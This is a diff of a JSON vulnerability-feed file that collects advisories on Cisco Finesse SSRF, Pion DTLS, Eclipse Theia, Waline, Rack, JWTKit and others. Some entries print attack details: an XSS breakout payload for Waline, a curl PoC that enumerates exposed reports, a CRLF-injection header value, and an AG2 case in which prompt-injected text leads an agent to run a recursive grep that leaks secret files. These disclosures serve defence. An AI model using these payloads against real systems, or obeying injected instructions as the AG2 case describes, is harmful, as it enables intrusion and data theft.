-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-141524"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": null,
-      "epss_percentile": null,
-      "stack_match": []
-    },
-    {
-      "id": "https://security.paloaltonetworks.com/CVE-2026-114938",
-      "title": "CVE-2026-114938 Portfolio Status: Impact of Java Vulnerability (CVE-2026-114938) on Palo Alto Networks Products (Severity: CRITICAL)",
-      "summary": "",
-      "link": "https://security.paloaltonetworks.com/CVE-2026-114938",
-      "published": "2026-12-01T22:30:00+00:00",
-      "source": "Palo Alto Security Advisories",
+      "id": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-finesse-ssrf-mmSuyugS?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Cisco%20Finesse%20Server-Side%20Request%20Forgery%20Vulnerability%26vs_k=1",
+      "title": "Cisco Finesse Server-Side Request Forgery Vulnerability",
+      "summary": "A vulnerability in the web-based management interface of Cisco Finesse could allow an unauthenticated, remote attacker to conduct server-side request forgery (SSRF) attacks through an affected device. This vulnerability is due to improper input validation for specific HTTP requests. An attacker could exploit this vulnerability by sending a crafted HTTP request to an affected device. A successful exploit could allow the attacker to obtain limited sensitive information for services that are associated with the affected device. Cisco has released software updates that address this vulnerability. There are no workarounds that address this vulnerability. This advisory is available at the following link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-finesse-ssrf-mmSuyugS Security Impact Rating: High CVE: CVE-2026-20362",
+      "link": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-finesse-ssrf-mmSuyugS?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Cisco%20Finesse%20Server-Side%20Request%20Forgery%20Vulnerability%26vs_k=1",
+      "published": "2026-12-03T13:30:20+00:00",
+      "source": "Cisco Security Advisories (PSIRT)",
       "tags": [
         "network",
-        "paloalto",
+        "cisco",
+        "psirt",
+        "advisory"
+      ],
+      "cve_ids": [
+        "CVE-2026-20362"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.00625,
+      "epss_percentile": 0.51339,
+      "stack_match": []
+    },
+    {
+      "id": "https://thehackernews.com/2026/12/critical-vbulletin-flaw-gets-public.html",
+      "title": "Critical vBulletin Flaw Gets Public Exploit for Unauthenticated Remote Code Execution",
+      "summary": "A proof-of-concept exploit is now public for a critical flaw in vBulletin that allows anyone without an account to run operating system commands on a self-hosted forum server.\n\nThe flaw, tracked as CVE-2026-137330 and named vBulletin2Shell, was fixed in a November 19 update, and security researcher Duarte Santos published his full analysis on Tuesday. No confirmed attacks using the flaw have",
+      "link": "https://thehackernews.com/2026/12/critical-vbulletin-flaw-gets-public.html",
+      "published": "2026-12-03T09:33:45+00:00",
+      "source": "The Hacker News Security",
+      "tags": [
+        "news",
+        "zeroday"
+      ],
+      "cve_ids": [
+        "CVE-2026-137330"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": null,
+      "epss_percentile": null,
+      "stack_match": []
+    },
+    {
+      "id": "CVE-2026-135390",
+      "title": "Pion DTLS: Client authentication bypass when client and server connections share a session store",
+      "summary": "### Summary\n\nPion DTLS does not distinguish sessions created by a client from sessions created by a server. When an application shares a SessionStore between its outbound connections and its listener, a malicious server previously contacted by the application can reuse the outbound session to bypass the listener's authentication requirements. This doesn't affect webrtc users.\n\nDiscovered by Anthropic's OSS Scanner `ANT-2026-ALO2G36N`\n\n### Details\n\nThe attacker must have completed an outbound connection initiated by the application, retain that connection's session secret, and be able to reach the application's listener. No credentials accepted by the listener are required.\n\nDuring DTLS 1.2 resumption, the listener looks up the peer-supplied session ID and accepts the returned session without checking which role created it. Client sessions are stored under a key derived from the remote address and server name. The malicious server can use that key to select the client's cached session and complete the handshake using the master secret it already knows.\n\n### Impact\n\nThe listener then accepts application data without running its normal PSK callback or client-certificate authentication checks. For example, a server trusted only for an outbound connection can gain access to a listener that requires a different PSK or a client certificate.\n\nThe fix https://github.com/pion/dtls/commit/2b234cd7174fc758372de0e479fc66515f54f631",
+      "link": "https://github.com/advisories/GHSA-cqhp-ggp7-58qj",
+      "published": "2026-12-03T01:53:00Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-135390"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.00576,
+      "epss_percentile": 0.48897,
+      "stack_match": []
+    },
+    {
+      "id": "CVE-2026-135389",
+      "title": "Pion DTLS: Client authentication bypass through premature DTLS 1.2 session caching",
+      "summary": "### Summary\n\nPion DTLS saves resumable sessions before the original handshake has completed client authentication. An unauthenticated attacker can create an unfinished session and then resume it to bypass required client-certificate authentication. This doesn't affect webrtc users.\n\nDiscovered by Anthropic's OSS Scanner `ANT-2026-8ECSI13S`\n\n### Details\n\nAffected servers must enable a SessionStore, negotiate a certificate-based cipher suite, and require client certificates through RequireAnyClientCert or RequireAndVerifyClientCert. The same mechanism can bypass a rejecting VerifyConnection callback.\n\nThe server stores the session ID and master secret after processing ClientKeyExchange, before receiving and validating the client's Finished message and enforcing the final authentication checks.\n\n### Impact\n\nAn attacker can omit the client Certificate message, send ClientKeyExchange, and leave the handshake unfinished. Because the attacker participated in the key exchange, it knows the resulting master secret. It can then open another connection and resume the cached session. The abbreviated handshake validates possession of that secret without enforcing the original client-authentication requirements.\n\nfixed by https://github.com/pion/dtls/commit/ce84b979bcb5449727b3ea5c57add4e1edb33284",
+      "link": "https://github.com/advisories/GHSA-hhpj-h56m-9f2p",
+      "published": "2026-12-03T01:50:44Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-135389"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.00735,
+      "epss_percentile": 0.55712,
+      "stack_match": []
+    },
+    {
+      "id": "CVE-2026-10055",
+      "title": "Eclipse Theia: SSRF and internal response disclosure via request-service RPC",
+      "summary": "### Impact\nA client that can reach the standard browser-facing `/services` messaging endpoint can invoke the `/services/request-service` RPC with an attacker-controlled URL. The Theia backend performs the HTTP request server-side via `BackendRequestFacade` (`packages/core/src/node/request/backend-request-facade.ts`) and returns the full response body, base64-encoded via `RequestContext.compress`, back to the caller.\n\nBecause the destination URL is neither validated nor allowlisted, this is a classic Server-Side Request Forgery (SSRF). In deployments where the Theia service connection is reachable by untrusted users, a remote attacker can:\n\n- Send HTTP requests to `localhost` or other backend-reachable hosts that are intentionally not exposed to the browser network boundary.\n- Read responses from internal HTTP endpoints (administrative interfaces, cloud instance metadata services, internal APIs, etc.).\n- Probe internal network topology by observing response status codes and timing.\n\nThe vulnerability is reachable through the standard Theia frontend/backend connection; no special configuration is required for the affected RPC to be exposed.\n\n**Who is impacted:** Any Theia-based product or deployment where the backend's `/services` connection is reachable by users who should not be able to send arbitrary HTTP requests from the backend host (for example, multi-tenant or publicly-reachable Theia deployments, or single-user deployments where the backend port is exposed).\n\n### Workarounds\n\nUntil a patched release is available, deployers can mitigate exposure by some combination of:\n\n- **Restrict network access to the Theia backend.** Do not expose the backend port to untrusted networks; place it behind authentication or a trusted reverse proxy.\n- **Block the RPC at the proxy layer.** If a reverse proxy is in front of Theia, reject or filter messages targeting the `/services/request-service` path on the websocket/JSON-RPC channel.\n- **Treat all users with access to the Thei",
+      "link": "https://github.com/advisories/GHSA-2m57-xxmh-v696",
+      "published": "2026-12-03T01:14:23Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-10055"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.00297,
+      "epss_percentile": 0.24001,
+      "stack_match": []
+    },
+    {
+      "id": "CVE-2026-69180",
+      "title": "TastyIgniter: Forged Webhook Payload Leads to Order Fraud Without Payment",
+      "summary": "# Security Advisory: Forged Webhook Payload Leads to Order Fraud Without Payment\n\n## Summary\n\n| Field | Details |\n|---|---|\n| **Package** | `tastyigniter/ti-ext-payregister` |\n| **Affected File** | `src/Payments/Stripe.php` \u2014 `getWebhookPayload()` (lines 741\u2013754) |\n| **Affected Versions** | All current versions (tested on v4.2.1) |\n| **CWE** | [CWE-345 \u2014 Insufficient Verification of Data Authenticity](https://cwe.mitre.org/data/definitions/345.html) |\n| **Reported** | 2026-04-20 |\n\n---\n\n## Description\n\nThe Stripe payment gateway webhook handler accepts forged webhook payloads **without signature verification** when the webhook secret is not configured. Because the webhook secret is an optional field (not enforced by validation), an unauthenticated attacker can send a crafted `payment_intent.succeeded` webhook to mark any order as paid without making an actual payment.\n\n---\n\n## Root Cause\n\nIn `src/Payments/Stripe.php`:\n\n```php\nprotected function getWebhookPayload(): array\n{\n    if (!$webhookSecret = $this->getWebhookSecret()) {\n        // No webhook secret configured \u2192 payload accepted WITHOUT any verification\n        return json_decode(request()->getContent(), true);\n    }\n\n    // Signature is only verified when the webhook secret IS configured\n    $event = Webhook::constructEvent(\n        request()->getContent(),\n        request()->header('stripe-signature'),\n        $webhookSecret,\n    );\n\n    return $event->toArray();\n}\n```\n\nWhen no webhook secret is set, the handler returns the raw, unverified request body directly. The webhook secret fields (`test_webhook_secret` / `live_webhook_secret`) are **optional** in the admin payment settings form \u2014 only the Publishable Key and Secret Key are enforced by validation.\n\nAdditionally, the webhook endpoint is explicitly excluded from CSRF protection in `Extension.php` (line 161):\n\n```php\nVerifyCsrfToken::except(['ti_payregister/*']);\n```\n\nThis means the endpoint is both **unauthenticated** and **CSRF-exempt**, making it triv",
+      "link": "https://github.com/advisories/GHSA-v7c9-gjc9-fv7g",
+      "published": "2026-12-03T00:38:15Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-69180"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": null,
+      "epss_percentile": null,
+      "stack_match": []
+    },
+    {
+      "id": "CVE-2026-14535",
+      "title": "Fickling MLAllowlist analysis can miss non-allowlisted imports",
+      "summary": "# Analysis\n\nThe issue was confirmed and resolved in https://github.com/trailofbits/fickling/commit/41ce7cb01edd97072994039574a2301ebb3f463d. Users are affected when running the `MLAllowlist` analysis pass _after_ another pass within the same analysis context, in which case it would fail to flag non-allowlisted imports. \n\nThis fix makes `MLAllowlist` functional again, and opt-in as originally intended, after upgrading to fix. If it is needed to scan ML pickles with an import allowlist, update calls to `check_safety()` to pass `MLAllowlist` in the `analyzer` parameter:\n\n```python\npickled = Pickled([ ... ])\nanalyzer = Analyzer([MLAllowlist()])\nres = check_safety(pickled, analyzer=analyzer)\n```\n\n# Original report\n\nUnsafeImportsML.analyze() unconditionally calls context.shorten_code(node) on every import, even ones it doesn't flag. MLAllowlist.analyze() then sees already_reported=True and skips its allowlist check entirely. MLAllowlist is dead code for all imports for the shared-context/pass-order qualification; but a fresh independent pass can report the import.\nNot an UnusedVariables bypass. Tests 1\u20132 in the PoC demonstrate the defect independently. MLAllowlist flags ast.parse as LIKELY_UNSAFE on a fresh context, returns 0 findings after UnsafeImportsML pollutes the shared state. Test 3 shows the full pipeline result.\n\nast.parse: not in UNSAFE_IMPORTS, not in ML_ALLOWLIST. check_safety() returns LIKELY_SAFE with 0 findings on 0.1.11. 139 stdlib modules are unblocked. Root cause is AnalysisContext.reported_shortened_code shared across all passes with no per-analyzer namespace.\n\n\nPoC (tested against 0.1.11 from PyPI):\n\n\"\"\"\nfickling MLAllowlist bypass via shorten_code shared state\n\nTested: fickling 0.1.11\n\"\"\"\n\nimport sys\n\nfrom fickling.analysis import (\n    AnalysisContext, UnsafeImportsML, check_safety, Severity\n)\nfrom fickling.ml import MLAllowlist, ML_ALLOWLIST\nfrom fickling.fickle import Pickled, UNSAFE_IMPORTS\nimport fickling.fickle as op\n\n\ndef build_payload(module: ",
+      "link": "https://github.com/advisories/GHSA-cffv-grgg-g429",
+      "published": "2026-12-03T00:34:32Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-14535"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.00332,
+      "epss_percentile": 0.28444,
+      "stack_match": [
+        "python"
+      ]
+    },
+    {
+      "id": "CVE-2026-141554",
+      "title": "AG2 SandboxShellTool: files hidden with `ignore` are still readable through recursive `grep` / `diff` in readonly mode",
+      "summary": "### Summary\n\n`SandboxShellTool(ignore=[...])` refuses a command when a path written in the command matches an ignore pattern. It does not look at files a program finds by itself. `readonly=True` allows `grep` and `diff`, and with `-r` they open every file under a directory, so `grep -r KEY .` prints the contents of `.env`, `*.key` and `secrets/**` while `cat .env` is refused.\n\nThe docs cover part of this. `website/docs/user-guide/tools/local_shell.mdx:112` says: \"`ignore` checks only the literal path words of the command. [...] A program that opens paths on its own (`sh -c`, `find`) is not covered; use an isolated backend for that.\" Both examples in that note are programs `readonly=True` does not allow. The built-in read-only list contains `grep`, `egrep`, `fgrep` and `diff` (`ag2/tools/sandbox/filter.py:25-43`), the same page recommends `grep -r --include='*.py'` in restricted mode (line 139), and `common_toolkits.mdx:346-347` introduces `ignore=[\"**/.env\", \"*.key\", \"secrets/**\"]` as \"Hide sensitive files from the agent\". An operator who combines `readonly=True` with `ignore` can reasonably expect those files to stay hidden, and they don't. If you read the note at line 112 as already covering recursive `grep`, I'm fine with closing this as a documentation issue.\n\n### Affected versions\n\nPyPI `ag2` 1.3.2 (latest, tested 2026-11-19) and 1.3.1 (tested 2026-11-15). `main` at `7a65080` has the same `filter.py`. Older releases were not checked.\n\n### Impact\n\nThe operator runs an agent with `SandboxShellTool(readonly=True, ignore=[...])` on a local directory that contains the ignored files, and the agent processes content the attacker wrote (a document, a web page, tool output). If the model follows an injected instruction to run `grep -r . .`, the ignored files come back in the tool result. I scripted the model turn and did not test a live model. To receive the data the attacker also needs an output channel in the deployment, such as the agent's reply or another tool. The ",
+      "link": "https://github.com/advisories/GHSA-xhqj-2fcc-8vf7",
+      "published": "2026-12-02T23:55:12Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-141554"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": null,
+      "epss_percentile": null,
+      "stack_match": []
+    },
+    {
+      "id": "CVE-2026-142590",
+      "title": "Rack: `Rack::Multipart::Parser` preserves CRLF from multipart part headers in parsed parameter names (incomplete fix for CVE-2026-26962)",
+      "summary": "## Summary\n\nThe fix for CVE-2026-26962 was incomplete. `Rack::Multipart::Parser` can still place a raw carriage return or line feed from a multipart part header into a parameter name in the application's params hash:\n\n* In Rack 3.1.16+ and 3.2, the parser unfolds folded (obs-fold) `Content-Type` and `Content-Disposition` values but not `Content-ID`. When a part has no usable `Content-Disposition` header, the part's name is taken from `Content-ID`, so a folded `Content-ID` value yields a parameter name containing CRLF.\n* In Rack 2.2, the quoted-string pattern used to extract header parameter values matches across line breaks, so a quoted `name` or `filename` containing CRLF is accepted as is, and a bare CR is accepted in a `Content-Type` value.\n\nIn both cases this is the same weakness as CVE-2026-26962, reached through a header or pattern the earlier fix did not cover.\n\n## Details\n\n### Rack 3.1.16 and later, Rack 3.2\n\nThe fix for CVE-2026-26962 added an `OBS_UNFOLD` substitution and applied it to the `Content-Type` and `Content-Disposition` values. The fallback branch that derives the part name from `Content-ID` was left unchanged:\n\n```ruby\ncontent_type = head[MULTIPART_CONTENT_TYPE, 1]\ncontent_type.gsub!(OBS_UNFOLD, '\\1') if content_type\n\nif (disposition = head[MULTIPART_CONTENT_DISPOSITION, 1]) && disposition.bytesize <= CONTENT_DISPOSITION_MAX_BYTES\n  disposition.gsub!(OBS_UNFOLD, '\\1')\n  # ...\nelse\n  name = head[MULTIPART_CONTENT_ID, 1]   # not unfolded\nend\n```\n\nA part containing `Content-ID: injected-id\\r\\n value` and no `Content-Disposition` produces the parameter name `\"injected-id\\r\\n value\"`. The branch is also reached when a `Content-Disposition` header is present but longer than `CONTENT_DISPOSITION_MAX_BYTES` (1536 bytes), so a part can carry a `Content-Disposition` and still have its name taken from a folded `Content-ID`. Any `multipart/*` content type, including `multipart/form-data`, reaches this code. `Content-Disposition` parameter names and values a",
+      "link": "https://github.com/advisories/GHSA-frgv-948x-h96g",
+      "published": "2026-12-02T23:38:48Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-142590"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": null,
+      "epss_percentile": null,
+      "stack_match": []
+    },
+    {
+      "id": "CVE-2026-64671",
+      "title": "Waline: UserList stored XSS via unescaped commenter fields",
+      "summary": "### Summary\n\nThe `@waline/client` `UserList` widget builds its DOM by concatenating server-returned commenter fields directly into `root.innerHTML` with no HTML escaping.\n\nThe commenter `nick` and `link` are stored and returned verbatim by the server (only the comment body is sanitized), and the `link` field is never sent to the spam filter.\n\nSo an unauthenticated visitor who posts a comment with `link = x\"><img src=x onerror=...>` achieves stored cross-site scripting that executes, with no interaction, in the browser of every visitor to a page that embeds the UserList widget.\n\n### Details\n\n`packages/client/src/widgets/userList.ts:106-133` builds `root.innerHTML` by concatenating `user.nick` (as element content at :117 and in the `aria-label`/`alt` attributes), `user.link` (in the `<a href>` and as content at :125), `user.avatar`, and `user.label`, all with no escaping. A commenter `link` of `x\"><img src=x onerror=...>` breaks out of the `href` attribute and injects a live element.\n\n`packages/client/src/widgets/recentComments.ts:73-78` has the identical unescaped-innerHTML pattern for `comment.nick`/`comment.url`, but it is NOT reachable as shipped: its client `getRecentComment` returns the wrapped `{errno,data}` object without unwrapping `.data`, so the `comments.length > 0` guard is false and the widget renders nothing. The live sink is UserList.\n\nOn the server the fields are never escaped:\n\n- `packages/server/src/logic/comment.js` validates only `url` and `comment` (both as strings); `nick` and `link` have no rule.\n- `packages/server/src/controller/comment.js` postAction stores `nick`/`link`/`url` verbatim (`:98-111`, `add(data)` `:215`), and `getRecentCommentList` (`:647-705`) returns them via `formatCmt`, which never HTML-escapes them.\n- `packages/server/src/controller/user.js:280-300` builds the UserList response for anonymous commenters by reading `{ nick, link }` straight off a comment row.\n\nOnly `comment.comment` is sanitized (`controller/comment.js:55`, ma",
+      "link": "https://github.com/advisories/GHSA-7w94-hxwm-gg99",
+      "published": "2026-12-02T22:34:40Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-64671"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.00273,
+      "epss_percentile": 0.20992,
+      "stack_match": []
+    },
+    {
+      "id": "GHSA-vf52-ppm4-c35w",
+      "title": "OpenTelemetry Collector gRPC zstd decoder permits pre-authentication memory exhaustion",
+      "summary": "## Summary\n\nThe OTLP/HTTP and OTLP/gRPC receive paths decode zstd-compressed requests without limiting the decoder's history window. A sender declares that window in a single header byte, and the decoder allocates it before producing any output. A tiny (about 10-byte) request can therefore make the collector allocate about 0.5 GiB of memory. Repeated requests can exhaust memory and crash the collector. No credentials are required on gRPC, even when receiver authentication is configured; HTTP requires passing authentication when enabled.\n\nUsers are only affected if their application collector config includes a component that serves requests through `confighttp` or `configgrpc`, such as an `otlp` receiver with the `http` or `grpc` protocol. For HTTP, zstd must be among the accepted `compression_algorithms`, which it is by default (`[\"\", \"gzip\", \"zstd\", \"zlib\", \"snappy\", \"deflate\", \"lz4\"]`). For gRPC, zstd is always offered by the server.\n\n## Details\n\nThe zstd frame format lets the sender declare the decoder's window size in one header byte. The klauspost/compress decoder allocates a buffer of about that size on the first block, and the library default allows windows up to 512 MiB. The collector built its decoders without `zstd.WithDecoderMaxWindow`:\n\n- **HTTP** (`config/confighttp/compression.go`): the zstd reader was created with only `WithDecoderConcurrency(1)`.\n- **gRPC** (`config/configgrpc/internal/grpccompression/zstd`): the encoder's window was capped at 512 KiB, but the decoder, which is the side an attacker controls, was left at the default.\n\nThe size limits from CVE-2024-36129 (`max_request_body_size` and `max_recv_msg_size_mib`) did not help. They cap the decompressed output read from the decoder, but this allocation happens inside the decoder, before any output exists. Pooled decoders also keep their large buffer for as long as they stay in the pool.\n\nOn gRPC, grpc-go decompresses the message in the transport before any interceptor runs. A receiver configu",
+      "link": "https://github.com/advisories/GHSA-vf52-ppm4-c35w",
+      "published": "2026-12-02T22:26:24Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2024-36129"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.01242,
+      "epss_percentile": 0.7008,
+      "stack_match": [
+        "windows"
+      ]
+    },
+    {
+      "id": "CVE-2026-142551",
+      "title": "JWTKit: Missing aud validation in Apple/Google/Microsoft identity tokens can enable cross-client authentication bypass",
+      "summary": "### Summary\n\n`AppleIdentityToken`, `GoogleIdentityToken`, and `MicrosoftIdentityToken` validate a signed ID token's issuer and expiry, but do not validate that the `aud` claim is intended for the current application.\n\nThis allows cross-client ID token reuse when an application relies on JWTKit's built-in vendor token verification as complete authentication. An attacker can obtain a legitimate Apple/Google/Microsoft ID token for an attacker-controlled OAuth/OIDC client and submit it to a different application using the same provider keys. JWTKit accepts the token even though its `aud` identifies the attacker's client, not the victim application.\n\nThe exact account-level impact depends on how the application maps provider identities, but the security boundary is already broken once a token issued for another relying party is accepted as a verified login token.\n\n### Details\n\n`JWTSigner.verify()` verifies the JWS signature and then automatically calls the payload's `verify(using:)` method:\n\n- `Sources/JWTKit/JWTSigner.swift:33-39`\n\n```swift\nguard try algorithm.verify(signature, signs: data) else {\n    throw JWTError.signatureVerificationFailed\n}\n\nlet (_, payload, _) = try parser.parse(token, as: Payload.self)\ntry await payload.verify(using: algorithm)\n```\n\nFor the vendor ID token payload types, `verify(using:)` does not check `audience`:\n\n- `Sources/JWTKit/Vendor/AppleIdentityToken.swift:85-90` checks only `iss` and `exp`\n- `Sources/JWTKit/Vendor/GoogleIdentityToken.swift:139-148` checks only `iss`, `sub` length, and `exp`\n- `Sources/JWTKit/Vendor/MicrosoftIdentityToken.swift:149-158` checks only `tid`/`iss` consistency and `exp`\n\nThe audience fields are decoded and documented as security-relevant, but are never enforced:\n\n- Apple: `audience` is documented as the application's `client_id`\n- Google: `audience` is documented as one of the application's OAuth client IDs\n- Microsoft: `audience` is documented as the app's Application ID, with a comment saying: \"Your app shou",
+      "link": "https://github.com/advisories/GHSA-gxx9-vxm7-hgrq",
+      "published": "2026-12-02T21:55:43Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-142551"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": null,
+      "epss_percentile": null,
+      "stack_match": []
+    },
+    {
+      "id": "CVE-2026-64858",
+      "title": "vulnerability-operator IDOR exposes vulnerability reports via unauthenticated Report Handler",
+      "summary": "### Summary\nAn unauthenticated information-disclosure vulnerability exposes all vulnerability scan reports served by the operator. The /report/ HTTP endpoint mounts a raw http.FileServer over the reports directory (default /reports) with no authentication, authorization, or middleware. Any client that can reach the operator's HTTP port (default 8080) can list and download every JSON vulnerability report, disclosing CVE IDs, affected package names/versions, and container image identifiers for every workload scanned in the cluster.\n\n### Details\nIn main.go, the report directory is served directly by Go's standard file server:\n\n- Line 39: http.FileServer(http.Dir(vuln.OperatorConfig.ReportsDir)) builds a handler that recursively serves every file under the configured reports directory (default /reports).\n- Line 43: this handler is registered under /report/ via http.Handle on the default net/http mux, with no wrapping authentication/authorization middleware.\n\nBecause http.FileServer also enables directory listing by default, an attacker does not need to know report filenames in advance \u2014 they can browse /report/ to enumerate the full set of files and then fetch each one. There is no credential check, session check, or origin restriction anywhere on this path.\n\nThe exposed reports contain sensitive security posture data: CVE identifiers, vulnerable package names and versions, and container image references for every scanned workload. This effectively hands an attacker a prioritized map of exploitable weaknesses across the cluster.\n\n### PoC\nPrerequisites: Unauthenticated. The attacker only needs network access to the operator pod on port 8080. In a default Kubernetes cluster with no NetworkPolicies, every pod can reach every other pod, so any workload in the cluster satisfies this \u2014 no credentials required.\n```bash\n# 1. Enumerate all files served under /report/\n#    (Go's http.FileServer serves a directory listing by default)\ncurl -v 'http://<operator-pod-ip>:8080/report/'",
+      "link": "https://github.com/advisories/GHSA-6v6c-4cxg-cc93",
+      "published": "2026-12-02T21:07:09Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-64858"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.01109,
+      "epss_percentile": 0.66867,
+      "stack_match": [
+        "kubernetes"
+      ]
+    },
+    {
+      "id": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nov2026-java-rce-eCa6ss9z?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerability%20in%20Oracle%20OpenJDK%20(Java4Shell)%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1",
+      "title": "Vulnerability in Oracle OpenJDK (Java4Shell) Affecting Cisco Products: November 2026",
+      "summary": "On November 17, 2026, Oracle announced the availability of fixes for a vulnerability in OpenJDK that could lead to remote code execution identified by CVE-2026-114938. The vulnerability affects OpenJDK Java 17.0.6 and later on x86-64 platforms when processing Base64 encoded content. For more information, see the Oracle Critical Security Patch Update Advisory - November 2026 and the OpenJDK Vulnerability Advisory: 2026/11/17 . For additional information, see the Talos blog post: Talos Threat Advisory CVE-2026-114938: Critical vulnerability in OpenJDK JAVA Important : If a product is not listed within this advisory, Cisco's review indicates that the product is not affected by this vulnerability. This advisory is available at the following link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nov2026-java-rce-eCa6ss9z Security Impact Rating: High CVE: CVE-2026-114938",
+      "link": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nov2026-java-rce-eCa6ss9z?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerability%20in%20Oracle%20OpenJDK%20(Java4Shell)%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1",
+      "published": "2026-12-02T19:47:23+00:00",
+      "source": "Cisco Security Advisories (PSIRT)",
+      "tags": [
+        "network",
+        "cisco",
         "psirt",
         "advisory"
       ],
@@ -439,19 +589,19 @@
       "stack_match": []
     },
     {
-      "id": "CVE-2026-141530",
-      "title": "Addressable pure IDNA implementation skips the nameprep bidi rule, so hosts under different domains can display identically",
